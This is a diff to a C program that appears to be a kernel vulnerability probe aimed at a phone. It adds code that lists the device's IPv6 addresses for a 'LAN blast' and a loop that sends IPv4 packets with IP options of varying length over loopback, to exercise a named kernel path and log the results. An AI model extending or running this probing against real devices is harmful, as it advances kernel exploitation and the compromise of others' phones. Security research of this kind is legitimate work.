@@ -458,6 +458,7 @@ static void ave_recon(void)
 #include <netinet/in.h>
 #include <netinet/ip6.h>
 #include <arpa/inet.h>
+#include <ifaddrs.h>
 #ifndef IPV6_RECVHOPOPTS
 #define IPV6_RECVHOPOPTS 61
 #define IPV6_RECVRTHDR   62
@@ -477,6 +478,23 @@ static void ipv6_send_raw(const uint8_t *pkt, size_t len)
 
 static void ipv6_recon(void)
 {
+    // dump interface addrs (need phone's global/link-local IPv6 for LAN blast)
+    {
+        struct ifaddrs *ifa = NULL;
+        if (getifaddrs(&ifa) == 0) {
+            for (struct ifaddrs *p = ifa; p; p = p->ifa_next) {
+                if (p->ifa_addr && p->ifa_addr->sa_family == AF_INET6) {
+                    char abuf[INET6_ADDRSTRLEN];
+                    struct sockaddr_in6 *s6 = (struct sockaddr_in6 *)p->ifa_addr;
+                    inet_ntop(AF_INET6, &s6->sin6_addr, abuf, sizeof(abuf));
+                    printf("[i] ipv6: addr %s on %s scope=%u\n",
+                           abuf, p->ifa_name, s6->sin6_scope_id);
+                }
+            }
+            freeifaddrs(ifa);
+        }
+    }
+
     const int port = 45678;
     int rx = socket(AF_INET6, SOCK_DGRAM, 0);
     if (rx < 0) { printf("[i] ipv6: rx socket errno=%d\n", errno); return; }
@@ -548,6 +566,61 @@ static void ipv6_recon(void)
             }
         }
     }
+    // IPv4 path: IP_OPTIONS setsockopt -> ip_output -> sbcreatecontrol_mbuf
+    {
+        int s4 = socket(AF_INET, SOCK_DGRAM, 0);
+        if (s4 >= 0) {
+            int one4 = 1;
+            setsockopt(s4, IPPROTO_IP, IP_RECVOPTS, &one4, sizeof(one4));
+            int rx4 = socket(AF_INET, SOCK_DGRAM, 0);
+            if (rx4 >= 0) {
+                setsockopt(rx4, IPPROTO_IP, IP_RECVOPTS, &one4, sizeof(one4));
+                struct sockaddr_in sa4 = {0};
+                sa4.sin_family = AF_INET;
+                sa4.sin_port = htons(port);
+                sa4.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+                bind(rx4, (struct sockaddr *)&sa4, sizeof(sa4));
+            }
+            uint8_t iobuf[40];
+            struct sockaddr_in dst4 = {0};
+            dst4.sin_family = AF_INET;
+            dst4.sin_port = htons(port);
+            dst4.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+            // IP options: NOP(1), RR/TS etc, max 40 bytes total header.
+            // try many option blobs of varying length
+            static const int ilens[] = {4, 8, 12, 16, 20, 24, 28, 32, 36, 40};
+            for (unsigned i = 0; i < sizeof(ilens)/sizeof(ilens[0]); i++) {
+                memset(iobuf, 0x07, sizeof(iobuf)); // RR-ish filler
+                iobuf[0] = 1; // NOP
+                int sr = setsockopt(s4, IPPROTO_IP, IP_OPTIONS, iobuf, ilens[i]);
+                int se = errno;
+                ssize_t sd = -1; int se2 = 0;
+                if (sr == 0) {
+                    sd = sendto(s4, payload, sizeof(payload), 0,
+                                (struct sockaddr *)&dst4, sizeof(dst4));
+                    se2 = errno;
+                }
+                printf("[i] ipv4: ipopts len=%d set=%d/%d send=%zd/%d\n",
+                       ilens[i], sr, se, sd, se2);
+                if (rx4 >= 0) {
+                    struct timeval tv = {0, 20000};
+                    setsockopt(rx4, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+                    uint8_t rb4[2048]; char cb4[2048];
+                    struct iovec iov4 = { rb4, sizeof(rb4) };
+                    struct msghdr mh4; memset(&mh4, 0, sizeof(mh4));
+                    mh4.msg_iov = &iov4; mh4.msg_iovlen = 1;
+                    mh4.msg_control = cb4; mh4.msg_controllen = sizeof(cb4);
+                    ssize_t rr4 = recvmsg(rx4, &mh4, MSG_DONTWAIT);
+                    if (rr4 > 0)
+                        printf("[i] ipv4: rx got %zd controllen=%u\n",
+                               rr4, (unsigned)mh4.msg_controllen);
+                }
+            }
+            if (rx4 >= 0) close(rx4);
+            close(s4);
+        }
+    }
+
     printf("[i] ipv6: sweep done\n");
     close(tx);
     close(rx);
